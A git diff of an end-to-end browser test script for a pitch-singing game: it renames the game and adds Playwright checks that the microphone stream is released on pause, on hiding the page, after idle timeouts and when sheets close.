@@ -1,12 +1,14 @@
 #!/usr/bin/env node
-// End-to-end checks: the built game (dist/pitch-pilot.html) in headless Chromium.
+// End-to-end checks: the built game (dist/zaxxatone.html) in headless Chromium.
 //
 // The "flights" play a whole song with a synthetic performance fed in where the
 // microphone would be (optionally mixed with a delayed copy of the game's own sound,
 // as a phone speaker next to its microphone would give) and check the score.
 // The "flows" click through the screens: menu, touch play, keyboard, pause, a refused
-// microphone, a real getUserMedia stream (Chromium's fake capture device), and the
-// ship's engines at set distances from the note.
+// microphone, a real getUserMedia stream (Chromium's fake capture device) and how long
+// the game holds on to it, the ship's engines at set distances from the note, damaged
+// and hostile things in the browser's storage, damaged MIDI files through the file
+// picker, and the page's content security policy.
 //
 //   node tests/e2e/run.mjs                 everything
 //   node tests/e2e/run.mjs in-tune echo    only the checks whose name contains a word
@@ -36,11 +38,11 @@ try {
 
 const here = path.dirname(fileURLToPath(import.meta.url));
 const root = path.resolve(here, '../..');
-const pageUrl = pathToFileURL(path.join(root, 'dist/pitch-pilot.html')).href;
+const pageUrl = pathToFileURL(path.join(root, 'dist/zaxxatone.html')).href;
 const work = path.join(root, '.work/e2e');
 fs.mkdirSync(path.join(work, 'shots'), { recursive: true });
-if (!fs.existsSync(path.join(root, 'dist/pitch-pilot.html'))) {
-  console.error('dist/pitch-pilot.html is missing: run `npm run build` first.');
+if (!fs.existsSync(path.join(root, 'dist/zaxxatone.html'))) {
+  console.error('dist/zaxxatone.html is missing: run `npm run build` first.');
   process.exit(2);
 }
 
@@ -65,22 +67,22 @@ async function open({ viewport = { width: 640, height: 400 }, launchArgs = [], p
   });
   page.on('pageerror', (e) => problems.push(`pageerror: ${e.message}`));
   await page.goto(pageUrl);
-  await page.waitForFunction(() => window.__pp && window.__pp.songs.length > 0);
+  await page.waitForFunction(() => window.__zx && window.__zx.songs.length > 0);
   return { browser, page, problems };
 }
 
 const state = (page) =>
   page.evaluate(() => {
-    const g = window.__pp.game;
-    const r = window.__pp.renderer;
+    const g = window.__zx.game;
+    const r = window.__zx.renderer;
     return { state: g.state, beat: g.beat, acc: g.accuracy, mode: g.mode, voiced: g.voiced, ship: g.shipMidi, touch: { ...g.touch }, glow: r.glow, sparks: r.sparks.n };
   });
 
 async function waitDone(page, song, speed = 1) {
   const seconds = ((song.totalBeats + 12) * 60) / (song.bpm * speed) + 15;
-  await page.waitForFunction(() => window.__pp.game.state === 'done', null, { timeout: seconds * 1000, polling: 200 });
+  await page.waitForFunction(() => window.__zx.game.state === 'done', null, { timeout: seconds * 1000, polling: 200 });
   return page.evaluate(() => {
-    const g = window.__pp.game;
+    const g = window.__zx.game;
     const r = g.results;
     const text = document.querySelector('#resultsBody').innerText;
     return {
@@ -113,9 +115,9 @@ async function fly(f) {
     const { page } = s;
     const settings = { mode: 'mic', speed: 1, tol: 'normal', guide: 'ping', guideVol: 0.7, metronome: false, offsetMs: 0, ...(f.settings || {}) };
     const sampleRate = await page.evaluate(async (st) => {
-      const pp = window.__pp;
-      Object.assign(pp.settings, st);
-      await pp.audio.unlock();
+      const zx = window.__zx;
+      Object.assign(zx.settings, st);
+      await zx.audio.unlock();
       let frames = 0;
       const t0 = performance.now();
       const tick = () => {
@@ -124,7 +126,7 @@ async function fly(f) {
       };
       requestAnimationFrame(tick);
       window.__fps = () => Math.round((frames * 1000) / (performance.now() - t0));
-      return pp.audio.ctx.sampleRate;
+      return zx.audio.ctx.sampleRate;
     }, settings);
 
     // optionally add a tune from a MIDI file first, through the real file input
@@ -141,7 +143,7 @@ async function fly(f) {
       if (wantShots) await page.screenshot({ path: path.join(work, 'shots', `${f.name}-import.png`) });
       await page.click('#importAdd');
       idInPage = await page.evaluate(() => {
-        const own = window.__pp.songs.filter((x) => x.custom);
+        const own = window.__zx.songs.filter((x) => x.custom);
         return own.length ? own[own.length - 1].id : null;
       });
       f.importSeen.card = await page.evaluate((id) => {
@@ -160,19 +162,19 @@ async function fly(f) {
     }
     await page.evaluate(
       async ({ id, b64, sampleRate, delay, echoGain, echoDelay }) => {
-        const pp = window.__pp;
+        const zx = window.__zx;
         let buffer = null;
         if (b64) {
           const bin = atob(b64);
           const bytes = new Uint8Array(bin.length);
           for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
           const data = new Float32Array(bytes.buffer);
-          buffer = pp.audio.ctx.createBuffer(1, data.length, sampleRate);
+          buffer = zx.audio.ctx.createBuffer(1, data.length, sampleRate);
           buffer.copyToChannel(data, 0);
         }
-        pp.game.inject = { buffer, delay, echoGain, echoDelay };
-        await pp.startSong(
-          pp.songs.find((x) => x.id === id),
+        zx.game.inject = { buffer, delay, echoGain, echoDelay };
+        await zx.startSong(
+          zx.songs.find((x) => x.id === id),
           'mic'
         );
       },
@@ -180,14 +182,14 @@ async function fly(f) {
     );
     // how hard the ship's engines burn and how many sparks are in the air, ten times a second
     await page.evaluate(() => {
-      const pp = window.__pp;
+      const zx = window.__zx;
       const log = (window.__fx = []);
       setInterval(() => {
-        if (pp.game.state === 'playing') log.push([pp.renderer.glow, pp.renderer.sparks.n]);
+        if (zx.game.state === 'playing') log.push([zx.renderer.glow, zx.renderer.sparks.n]);
       }, 100);
     });
     if (wantShots && f.shotAt) {
-      await page.waitForFunction(() => window.__pp.game.state === 'playing', null, { timeout: 20000 });
+      await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 20000 });
       await sleep(f.shotAt * 1000);
       await page.screenshot({ path: path.join(work, 'shots', `${f.name}-flight.png`) });
     }
@@ -514,9 +516,9 @@ async function flowTouch() {
     const { page } = s;
     await page.click('#modes button[data-mode="touch"]');
     await page.click(`button.song[data-id="${song.id}"]`);
-    await page.waitForFunction(() => window.__pp.game.state === 'countin');
+    await page.waitForFunction(() => window.__zx.game.state === 'countin');
     const ys = await page.evaluate((midis) => {
-      const r = window.__pp.renderer;
+      const r = window.__zx.renderer;
       const h = window.innerHeight;
       const map = {};
       for (const m of midis) {
@@ -579,7 +581,7 @@ async function flowKeyboardPause() {
     const { page } = s;
     await page.click('#modes button[data-mode="touch"]');
     await page.click(`button.song[data-id="${song.id}"]`);
-    await page.waitForFunction(() => window.__pp.game.state === 'playing', null, { timeout: 20000 });
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 20000 });
     await page.keyboard.down('ArrowUp');
     let st = await state(page);
     out.push(['keyboard: up arrow sounds one semitone above the lowest note', st.touch.on && st.touch.midi === song.minMidi + 1, JSON.stringify(st.touch)]);
@@ -596,33 +598,33 @@ async function flowKeyboardPause() {
     // pause and resume
     await sleep(600);
     await page.keyboard.press('Escape');
-    await page.waitForFunction(() => window.__pp.game.state === 'paused');
-    const p1 = await page.evaluate(() => ({ beat: window.__pp.game.beat, ctx: window.__pp.audio.ctx.state, sheet: !document.querySelector('#pause').hidden }));
+    await page.waitForFunction(() => window.__zx.game.state === 'paused');
+    const p1 = await page.evaluate(() => ({ beat: window.__zx.game.beat, ctx: window.__zx.audio.ctx.state, sheet: !document.querySelector('#pause').hidden }));
     await sleep(1200);
-    const p2 = await page.evaluate(() => ({ beat: window.__pp.game.beat, ctx: window.__pp.audio.ctx.state }));
+    const p2 = await page.evaluate(() => ({ beat: window.__zx.game.beat, ctx: window.__zx.audio.ctx.state }));
     out.push(['pause: sheet shown, sound suspended', p1.sheet && p2.ctx === 'suspended', `${p1.sheet} ${p2.ctx}`]);
     out.push(['pause: the song does not move on while paused', Math.abs(p2.beat - p1.beat) < 0.05, `${p1.beat.toFixed(2)} → ${p2.beat.toFixed(2)}`]);
     if (wantShots) await page.screenshot({ path: path.join(work, 'shots', 'paused.png') });
     await page.click('#btnResume');
     await page.waitForFunction(() => !document.querySelector('#pill').hidden);
-    await page.waitForFunction(() => window.__pp.game.state === 'playing', null, { timeout: 8000 });
-    const p3 = await page.evaluate(() => window.__pp.game.beat);
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 8000 });
+    const p3 = await page.evaluate(() => window.__zx.game.beat);
     out.push(['pause: resumes from where it stopped after a countdown', p3 - p2.beat >= -0.05 && p3 - p2.beat < 0.6, `${p2.beat.toFixed(2)} → ${p3.toFixed(2)}`]);
     await sleep(500);
-    const p4 = await page.evaluate(() => window.__pp.game.beat);
+    const p4 = await page.evaluate(() => window.__zx.game.beat);
     out.push(['pause: the song moves on again', p4 > p3 + 0.2, `${p3.toFixed(2)} → ${p4.toFixed(2)}`]);
 
     // quit to the list
     await page.click('#btnPause');
-    await page.waitForFunction(() => window.__pp.game.state === 'paused');
+    await page.waitForFunction(() => window.__zx.game.state === 'paused');
     await page.click('#btnQuit');
-    const back = await page.evaluate(() => ({ menu: !document.querySelector('#menu').hidden, state: window.__pp.game.state, hud: document.querySelector('#hud').hidden }));
+    const back = await page.evaluate(() => ({ menu: !document.querySelector('#menu').hidden, state: window.__zx.game.state, hud: document.querySelector('#hud').hidden }));
     out.push(['pause: quitting returns to the song list', back.menu && back.state === 'idle' && back.hud, JSON.stringify(back)]);
 
     // the chosen way of playing survives a reload
     await page.reload();
-    await page.waitForFunction(() => window.__pp && window.__pp.songs.length > 0);
-    const mode = await page.evaluate(() => window.__pp.settings.mode);
+    await page.waitForFunction(() => window.__zx && window.__zx.songs.length > 0);
+    const mode = await page.evaluate(() => window.__zx.settings.mode);
     out.push(['settings: the chosen way to play is remembered', mode === 'touch', mode]);
     out.push(['keyboard and pause: no console errors', s.problems.length === 0, s.problems.join(' | ')]);
   } finally {
@@ -639,7 +641,7 @@ async function flowDemo() {
     const { page } = s;
     await page.click('#modes button[data-mode="listen"]');
     await page.click(`button.song[data-id="${song.id}"]`);
-    await page.waitForFunction(() => window.__pp.game.state === 'playing', null, { timeout: 20000 });
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 20000 });
     await sleep(3000);
     if (wantShots) await page.screenshot({ path: path.join(work, 'shots', 'demo-phone-landscape.png') });
     const r = await waitDone(page, song);
@@ -673,18 +675,18 @@ async function flowMicRefused() {
       out.push([`${tag}: the instrument choice is offered`, !!micBtn && !micBtn.disabled, JSON.stringify(modes)]);
       await page.click('#modes button[data-mode="mic"]');
       await page.click('button.song[data-id="warm-up"]');
-      await page.waitForFunction(() => !document.querySelector('#problem').hidden || window.__pp.game.state !== 'idle', null, { timeout: 15000 });
+      await page.waitForFunction(() => !document.querySelector('#problem').hidden || window.__zx.game.state !== 'idle', null, { timeout: 15000 });
       const p = await page.evaluate(() => ({
         shown: !document.querySelector('#problem').hidden,
         text: document.querySelector('#problemText').innerText,
         touch: !document.querySelector('#problemTouch').hidden,
-        state: window.__pp.game.state,
+        state: window.__zx.game.state,
       }));
       if (wantShots) await page.screenshot({ path: path.join(work, 'shots', `${tag.replace(/ /g, '-')}.png`) });
       out.push([`${tag}: an explanation is shown instead of a dead screen`, p.shown && p.state === 'idle' && expectText.test(p.text), p.text]);
       out.push([`${tag}: touch is offered`, p.touch, '']);
       await page.click('#problemTouch');
-      await page.waitForFunction(() => window.__pp.game.state === 'countin' || window.__pp.game.state === 'playing', null, { timeout: 8000 });
+      await page.waitForFunction(() => window.__zx.game.state === 'countin' || window.__zx.game.state === 'playing', null, { timeout: 8000 });
       const st = await state(page);
       out.push([`${tag}: the song starts in touch mode`, st.mode === 'touch', st.mode]);
       const errs = s.problems.filter((x) => !/Permission|NotAllowed|NotFound/i.test(x));
@@ -696,7 +698,26 @@ async function flowMicRefused() {
   return out;
 }
 
-// A real getUserMedia stream: Chromium's fake capture device playing a steady E4.
+// A real getUserMedia stream: Chromium's fake capture device playing a steady E4. And how
+// long the game holds on to the microphone: every stream the page is given is watched from
+// inside it, so "let go" means the stream's tracks were stopped, not only that the game says so.
+function watchStreams() {
+  const md = navigator.mediaDevices;
+  if (!md || !md.getUserMedia) return;
+  const real = md.getUserMedia.bind(md);
+  window.__streams = [];
+  md.getUserMedia = async (constraints) => {
+    const stream = await real(constraints);
+    window.__streams.push(stream);
+    return stream;
+  };
+}
+const held = (page) =>
+  page.evaluate(() => {
+    const tracks = (window.__streams || []).flatMap((x) => x.getTracks());
+    return { open: window.__zx.mic.open, live: tracks.filter((t) => t.readyState === 'live').length, asked: (window.__streams || []).length };
+  });
+
 async function flowRealStream() {
   const song = songById(JBC);
   const sr = 48000;
@@ -707,10 +728,13 @@ async function flowRealStream() {
     viewport: { width: 640, height: 400 },
     permissions: ['microphone'],
     launchArgs: ['--use-fake-device-for-media-stream', '--use-fake-ui-for-media-stream', `--use-file-for-fake-audio-capture=${wav}`],
+    init: watchStreams,
   });
   const out = [];
   try {
     const { page } = s;
+    const atStart = await held(page);
+    out.push(['real stream: nothing is asked of the microphone until it is needed', !atStart.open && atStart.asked === 0, JSON.stringify(atStart)]);
     await page.click('#modes button[data-mode="mic"]');
     await page.click('#btnCheck');
     await page.waitForFunction(() => !document.querySelector('#check').hidden, null, { timeout: 10000 });
@@ -719,16 +743,38 @@ async function flowRealStream() {
       note: document.querySelector('#checkNote').innerText,
       cents: document.querySelector('#checkCents').innerText,
       diag: document.querySelector('#diag').innerText,
-      open: window.__pp.mic.open,
-      virtual: window.__pp.mic.virtual,
+      open: window.__zx.mic.open,
+      virtual: window.__zx.mic.virtual,
     }));
     if (wantShots) await page.screenshot({ path: path.join(work, 'shots', 'sound-check.png') });
     out.push(['real stream: the sound check opens the microphone', c.open && !c.virtual, `${c.open} ${c.virtual}`]);
     out.push(['real stream: the sound check names the note (E)', /^E/.test(c.note.trim()), c.note]);
     out.push(['real stream: and shows it about 18 cents sharp', /\b(1[4-9]|2[0-2]) cents sharp/.test(c.cents), c.cents]);
     await page.click('#btnCheckDone');
+    const afterCheck = await held(page);
+    out.push(['real stream: closing the sound check lets the microphone go', !afterCheck.open && afterCheck.live === 0 && afterCheck.asked === 1, JSON.stringify(afterCheck)]);
+
+    // a page that is not showing does not listen
+    await page.click('#btnCheck');
+    await page.waitForFunction(() => window.__zx.mic.open, null, { timeout: 10000 });
+    await page.evaluate(() => {
+      Object.defineProperty(document, 'hidden', { configurable: true, get: () => true });
+      Object.defineProperty(document, 'visibilityState', { configurable: true, get: () => 'hidden' });
+      document.dispatchEvent(new Event('visibilitychange'));
+    });
+    const sheetOpen = await page.evaluate(() => !document.querySelector('#check').hidden);
+    const afterHide = await held(page);
+    out.push(['real stream: hiding the page closes the sound check and lets the microphone go', !sheetOpen && !afterHide.open && afterHide.live === 0 && afterHide.asked === 2, `sheet ${sheetOpen} ${JSON.stringify(afterHide)}`]);
+    await page.evaluate(() => {
+      delete document.hidden;
+      delete document.visibilityState;
+      document.dispatchEvent(new Event('visibilitychange'));
+    });
+
     await page.click(`button.song[data-id="${song.id}"]`);
     const r = await waitDone(page, song);
+    const onResults = await held(page);
+    out.push(['real stream: the microphone is kept on the results sheet, for a second go', onResults.open && onResults.live === 1, JSON.stringify(onResults)]);
     // E4 is right for the notes that are E and wrong for the rest.
     const spb = 60 / song.bpm;
     let eSec = 0;
@@ -740,7 +786,181 @@ async function flowRealStream() {
     const share = eSec / allSec;
     out.push(['real stream: a held E scores about the share of the tune that is E', Math.abs(r.accuracy - share) < 0.15, `${pct(r.accuracy)} against ${pct(share)}`]);
     out.push(['real stream: the player was heard', r.heard === true, '']);
+
+    // left alone on the results, the game lets the microphone go by itself
+    let idle = onResults;
+    const t0 = Date.now();
+    while (Date.now() - t0 < 28000) {
+      idle = await held(page);
+      if (!idle.open) break;
+      await sleep(500);
+    }
+    const waited = (Date.now() - t0) / 1000;
+    out.push(['real stream: left on the results, the microphone is let go after about 20 seconds', !idle.open && idle.live === 0 && waited > 14, `${waited.toFixed(0)} s ${JSON.stringify(idle)}`]);
+    // flying again asks for it again; leaving for the song list lets it go at once
+    await page.click('#btnAgain');
+    await page.waitForFunction(() => window.__zx.mic.open && ['countin', 'playing'].includes(window.__zx.game.state), null, { timeout: 15000 });
+    const again = await held(page);
+    out.push(['real stream: flying again opens it again', again.open && again.live === 1 && again.asked === 4, JSON.stringify(again)]);
+    await page.keyboard.press('Escape');
+    await page.waitForFunction(() => window.__zx.game.state === 'paused');
+    await page.click('#btnQuit');
+    const left = await held(page);
+    out.push(['real stream: going back to the song list lets it go at once, and no stream is left running', !left.open && left.live === 0 && left.asked === 4, JSON.stringify(left)]);
     out.push(['real stream: no console errors', s.problems.length === 0, s.problems.join(' | ')]);
+  } finally {
+    await s.browser.close();
+  }
+  return out;
+}
+
+// Pausing a flight that is flown with the microphone: the song waits and goes on from the
+// beat it stopped at, however the microphone was let go and opened again in between; a pause
+// that lasts does not keep the microphone; and a page out of sight neither listens nor flies.
+async function flowMicPause() {
+  const song = songById(JBC);
+  const sr = 48000;
+  const tone = renderTone({ sampleRate: sr, seconds: 4, kind: 'otama', freq: midiToFreq(64), amp: 0.25, noise: 0.002, startPhase: 0 });
+  const wav = path.join(work, 'steady-e4-pause.wav');
+  fs.writeFileSync(wav, encodeWav(tone, sr));
+  const s = await open({
+    viewport: { width: 640, height: 400 },
+    permissions: ['microphone'],
+    launchArgs: ['--use-fake-device-for-media-stream', '--use-fake-ui-for-media-stream', `--use-file-for-fake-audio-capture=${wav}`],
+    init: watchStreams,
+  });
+  const out = [];
+  const hide = (page) =>
+    page.evaluate(() => {
+      Object.defineProperty(document, 'hidden', { configurable: true, get: () => true });
+      Object.defineProperty(document, 'visibilityState', { configurable: true, get: () => 'hidden' });
+      document.dispatchEvent(new Event('visibilitychange'));
+    });
+  const show = (page) =>
+    page.evaluate(() => {
+      delete document.hidden;
+      delete document.visibilityState;
+      document.dispatchEvent(new Event('visibilitychange'));
+    });
+  const now = (page) =>
+    page.evaluate(() => {
+      const z = window.__zx;
+      return {
+        state: z.game.state,
+        beat: z.game.beat,
+        sound: z.audio.ctx.state,
+        clock: z.audio.ctx.currentTime,
+        sheet: !document.querySelector('#pause').hidden,
+        pill: document.querySelector('#pill').hidden ? '' : document.querySelector('#pill').textContent,
+        voiced: z.game.voiced,
+      };
+    });
+  const paused = async (page) => {
+    await page.waitForFunction(() => window.__zx.game.state === 'paused' && window.__zx.audio.ctx.state !== 'running', null, { timeout: 8000 });
+    return now(page);
+  };
+  const goesOn = async (page) => {
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 15000, polling: 20 });
+    return now(page);
+  };
+  const same = (from, to) => to.beat - from.beat < 0.6 && to.beat - from.beat > -0.1; // a beat is about half a second
+  const span = (from, to) => `beat ${from.beat.toFixed(2)} to ${to.beat.toFixed(2)}`;
+  try {
+    const { page } = s;
+    await page.click('#modes button[data-mode="mic"]');
+    await page.click(`button.song[data-id="${song.id}"]`);
+    await page.waitForFunction(() => window.__zx.game.state === 'playing' && window.__zx.game.beat > 2, null, { timeout: 30000 });
+
+    // 1. out of sight in mid-flight
+    await hide(page);
+    const p1 = await paused(page);
+    const h1 = await held(page);
+    out.push(['mic pause: out of sight in mid-flight, the flight is paused and the microphone let go', p1.state === 'paused' && !h1.open && h1.live === 0 && h1.asked === 1, JSON.stringify(h1)]);
+    await sleep(1200);
+    await show(page);
+    await page.click('#btnResume');
+    await sleep(900); // in the middle of "Resuming in 3"
+    const mid = await now(page);
+    const hm = await held(page);
+    out.push([
+      'mic pause: while the player is counted back in, the microphone is open again and the sound, and so the song, still paused',
+      mid.state === 'paused' && /Resuming/.test(mid.pill) && hm.open && hm.live === 1 && mid.sound !== 'running' && mid.clock === p1.clock,
+      `${mid.state}, sound ${mid.sound}, clock ${p1.clock.toFixed(3)} to ${mid.clock.toFixed(3)}, "${mid.pill}", ${JSON.stringify(hm)}`,
+    ]);
+    const r1 = await goesOn(page);
+    out.push(['mic pause: and the tune goes on from the beat it stopped at', same(p1, r1), span(p1, r1)]);
+    await sleep(1200);
+    const heard = await now(page);
+    const h2 = await held(page);
+    out.push(['mic pause: the flight hears the player again', heard.voiced === true && h2.open && h2.live === 1 && h2.asked === 2, `voiced ${heard.voiced} ${JSON.stringify(h2)}`]);
+
+    // 2. a pause that lasts
+    await page.keyboard.press('p');
+    const p2 = await paused(page);
+    const hp = await held(page);
+    out.push(['mic pause: paused by the player, the microphone is kept for a short break', hp.open && hp.live === 1, JSON.stringify(hp)]);
+    let idle = hp;
+    const t0 = Date.now();
+    while (Date.now() - t0 < 28000) {
+      idle = await held(page);
+      if (!idle.open) break;
+      await sleep(500);
+    }
+    const waited = (Date.now() - t0) / 1000;
+    out.push(['mic pause: and let go after about 20 seconds of it', !idle.open && idle.live === 0 && waited > 14, `${waited.toFixed(0)} s ${JSON.stringify(idle)}`]);
+    await page.click('#btnResume');
+    const r2 = await goesOn(page);
+    const h3 = await held(page);
+    out.push(['mic pause: resuming opens it again and goes on from the same beat', h3.open && h3.live === 1 && h3.asked === 3 && same(p2, r2), `${span(p2, r2)} ${JSON.stringify(h3)}`]);
+    // it stays open now that the flight is going on: the idle timer of the pause is gone
+    await sleep(1500);
+
+    // 3. out of sight while being counted back in
+    await page.keyboard.press('p');
+    const p3 = await paused(page);
+    await page.click('#btnResume');
+    await sleep(500);
+    await hide(page);
+    await sleep(2600); // the count would have run out by now
+    const st = await now(page);
+    const h4 = await held(page);
+    out.push([
+      'mic pause: out of sight while being counted back in, the flight stays paused, with the pause sheet up and the microphone let go',
+      st.state === 'paused' && st.sheet && st.pill === '' && st.sound !== 'running' && !h4.open && h4.live === 0,
+      `${st.state}, sheet ${st.sheet}, "${st.pill}", sound ${st.sound}, ${JSON.stringify(h4)}`,
+    ]);
+    await show(page);
+    await page.click('#btnResume');
+    const r3 = await goesOn(page);
+    const h5 = await held(page);
+    out.push(['mic pause: and it still goes on from the same beat afterwards', same(p3, r3) && h5.open && h5.live === 1, `${span(p3, r3)} ${JSON.stringify(h5)}`]);
+
+    // 4. the sound check, left by another sheet opening over it
+    await page.keyboard.press('p');
+    await paused(page);
+    await page.click('#btnQuit');
+    await page.click('#btnCheck');
+    await page.waitForFunction(() => window.__zx.mic.open && !document.querySelector('#check').hidden, null, { timeout: 10000 });
+    await page.setInputFiles('#midiFile', { name: 'silent-night.mid', mimeType: 'audio/midi', buffer: Buffer.from(midiOf('silent-night')) });
+    await page.waitForFunction(() => !document.querySelector('#import').hidden, null, { timeout: 8000 });
+    const h6 = await held(page);
+    const checkGone = await page.evaluate(() => document.querySelector('#check').hidden);
+    out.push(['mic pause: a sound check ended by another sheet opening over it lets the microphone go', checkGone && !h6.open && h6.live === 0, JSON.stringify(h6)]);
+    await page.click('#importCancel');
+    // and opening the sound check while it is open does not end it
+    await page.click('#btnCheck');
+    await page.waitForFunction(() => window.__zx.mic.open, null, { timeout: 10000 });
+    await page.evaluate(() => document.querySelector('#btnCheck').click());
+    await sleep(600);
+    const h7 = await held(page);
+    out.push(['mic pause: asking for the sound check while it is open leaves it open and listening', h7.open && h7.live === 1, JSON.stringify(h7)]);
+    await page.click('#btnCheckDone');
+    const h8 = await held(page);
+    out.push(['mic pause: nothing is left listening at the end', !h8.open && h8.live === 0, JSON.stringify(h8)]);
+    out.push(['mic pause: no console errors', s.problems.length === 0, s.problems.join(' | ')]);
+  } catch (err) {
+    // what was seen up to here still counts
+    out.push(['mic pause: ran to the end', false, String(err && err.message ? err.message : err).split('\n')[0]]);
   } finally {
     await s.browser.close();
   }
@@ -768,7 +988,7 @@ function serveDir(dir) {
 
 async function flowEmbedded() {
   const out = [];
-  const game = await serveDir(path.join(root, 'dist/artifact'));
+  const game = await serveDir(path.join(root, 'dist/site'));
   const hostDir = path.join(work, 'host');
   fs.mkdirSync(hostDir, { recursive: true });
   const src = `http://127.0.0.1:${game.address().port}/index.html`;
@@ -789,13 +1009,13 @@ async function flowEmbedded() {
         page.on('pageerror', (e) => problems.push(`pageerror: ${e.message}`));
         await page.goto(`http://localhost:${host.address().port}/${variant}.html`);
         const frame = await (await page.waitForSelector('iframe')).contentFrame();
-        await frame.waitForFunction(() => window.__pp && window.__pp.songs.length > 0, null, { timeout: 15000 });
+        await frame.waitForFunction(() => window.__zx && window.__zx.songs.length > 0, null, { timeout: 15000 });
         await sleep(600);
         const m = await frame.evaluate(() => ({
           note: document.querySelector('#micNote').innerText,
           noteShown: !document.querySelector('#micNote').hidden,
           micDisabled: document.querySelector('#modes button[data-mode="mic"]').disabled,
-          mode: window.__pp.settings.mode,
+          mode: window.__zx.settings.mode,
           toast: document.querySelector('#toast').hidden ? '' : document.querySelector('#toast').innerText,
           songs: document.querySelectorAll('button.song').length,
         }));
@@ -805,12 +1025,12 @@ async function flowEmbedded() {
         out.push([`${variant}: instrument play is switched off, touch is selected`, m.micDisabled && m.mode === 'touch', `${m.micDisabled} ${m.mode}`]);
         out.push([`${variant}: the scenery picture loads from its own file`, !/could not be loaded/.test(m.toast), m.toast]);
         await frame.click('button.song[data-id="warm-up"]');
-        await frame.waitForFunction(() => window.__pp.game.state === 'playing', null, { timeout: 20000 });
+        await frame.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 20000 });
         const box = await (await page.$('iframe')).boundingBox();
         await page.mouse.move(box.x + box.width / 2, box.y + box.height * 0.5);
         await page.mouse.down();
         await sleep(700);
-        const st = await frame.evaluate(() => ({ on: window.__pp.game.touch.on, voiced: window.__pp.game.voiced, beat: window.__pp.game.beat, ctx: window.__pp.audio.ctx.state }));
+        const st = await frame.evaluate(() => ({ on: window.__zx.game.touch.on, voiced: window.__zx.game.voiced, beat: window.__zx.game.beat, ctx: window.__zx.audio.ctx.state }));
         if (wantShots) await page.screenshot({ path: path.join(work, 'shots', `embedded-${variant}-play.png`) });
         await page.mouse.up();
         out.push([`${variant}: pressing on the scene plays a note and the song runs`, st.on && st.voiced && st.beat > 0.3 && st.ctx === 'running', JSON.stringify(st)]);
@@ -842,7 +1062,7 @@ async function flowOwnSongs() {
     await page.fill('#importName', 'Stille Nacht <b>');
     await page.click('#importAdd');
     const after = await page.evaluate(() => ({
-      own: window.__pp.songs.filter((x) => x.custom).map((x) => x.title),
+      own: window.__zx.songs.filter((x) => x.custom).map((x) => x.title),
       html: document.querySelector('.own .song .t').innerHTML,
       toast: document.querySelector('#toast').innerText,
     }));
@@ -851,9 +1071,9 @@ async function flowOwnSongs() {
     if (wantShots) await page.screenshot({ path: path.join(work, 'shots', 'own-songs.png'), fullPage: false });
 
     await page.reload();
-    await page.waitForFunction(() => window.__pp && window.__pp.songs.length > 0);
+    await page.waitForFunction(() => window.__zx && window.__zx.songs.length > 0);
     const kept = await page.evaluate(() => {
-      const own = window.__pp.songs.filter((x) => x.custom);
+      const own = window.__zx.songs.filter((x) => x.custom);
       return { n: own.length, notes: own[0] ? own[0].notes.length : 0, beats: own[0] ? own[0].beatsPerBar : 0 };
     });
     out.push(['own songs: still there after a reload, with its notes', kept.n === 1 && kept.notes === songById('silent-night').notes.length && kept.beats === 3, JSON.stringify(kept)]);
@@ -861,19 +1081,19 @@ async function flowOwnSongs() {
     // it plays
     await page.click('#modes button[data-mode="listen"]');
     await page.click('.own button.song');
-    await page.waitForFunction(() => window.__pp.game.state === 'playing', null, { timeout: 20000 });
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 20000 });
     await sleep(1500);
     const st = await state(page);
     out.push(['own songs: the imported tune plays', st.state === 'playing' && st.beat > 0.5, JSON.stringify({ state: st.state, beat: st.beat })]);
     await page.keyboard.press('Escape');
-    await page.waitForFunction(() => window.__pp.game.state === 'paused');
+    await page.waitForFunction(() => window.__zx.game.state === 'paused');
     await page.click('#btnQuit');
 
     await page.click('.own button.rm');
-    const gone = await page.evaluate(() => ({ n: window.__pp.songs.filter((x) => x.custom).length, cards: document.querySelectorAll('.own').length }));
+    const gone = await page.evaluate(() => ({ n: window.__zx.songs.filter((x) => x.custom).length, cards: document.querySelectorAll('.own').length }));
     await page.reload();
-    await page.waitForFunction(() => window.__pp && window.__pp.songs.length > 0);
-    const still = await page.evaluate(() => window.__pp.songs.filter((x) => x.custom).length);
+    await page.waitForFunction(() => window.__zx && window.__zx.songs.length > 0);
+    const still = await page.evaluate(() => window.__zx.songs.filter((x) => x.custom).length);
     out.push(['own songs: Remove takes it away for good', gone.n === 0 && gone.cards === 0 && still === 0, `${JSON.stringify(gone)} ${still}`]);
     out.push(['own songs: no console errors', s.problems.length === 0, s.problems.join(' | ')]);
   } finally {
@@ -888,30 +1108,30 @@ async function flowEngines() {
   const out = [];
   const start = async (page) => {
     await page.evaluate(async () => {
-      const pp = window.__pp;
-      pp.settings.speed = 0.6;
-      pp.settings.tol = 'normal';
-      await pp.audio.unlock();
+      const zx = window.__zx;
+      zx.settings.speed = 0.6;
+      zx.settings.tol = 'normal';
+      await zx.audio.unlock();
       window.__drive = { on: false, cents: 0 };
       const tick = () => {
-        const g = pp.game;
+        const g = zx.game;
         if (g.song && (g.state === 'countin' || g.state === 'playing')) g.setTouch(window.__drive.on, g.song.notes[g.targetIdx].midi + window.__drive.cents / 100);
         requestAnimationFrame(tick);
       };
       requestAnimationFrame(tick);
-      await pp.startSong(
-        pp.songs.find((x) => x.id === 'silent-night'),
+      await zx.startSong(
+        zx.songs.find((x) => x.id === 'silent-night'),
         'touch'
       );
     });
-    await page.waitForFunction(() => window.__pp.game.state === 'playing', null, { timeout: 30000 });
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 30000 });
   };
   const drive = (page, on, cents) => page.evaluate(({ on, cents }) => Object.assign(window.__drive, { on, cents }), { on, cents });
   // Let the sparks of the last setting die away, then take the middle reading of a second.
   const reading = async (page) => {
     await sleep(1500);
     return page.evaluate(async () => {
-      const r = window.__pp.renderer;
+      const r = window.__zx.renderer;
       const glow = [];
       const n = [];
       const colors = new Set();
@@ -960,16 +1180,16 @@ async function flowEngines() {
     // back onto the note: a ring of sparks as the pitch locks on
     await drive(page, true, 0);
     await sleep(500);
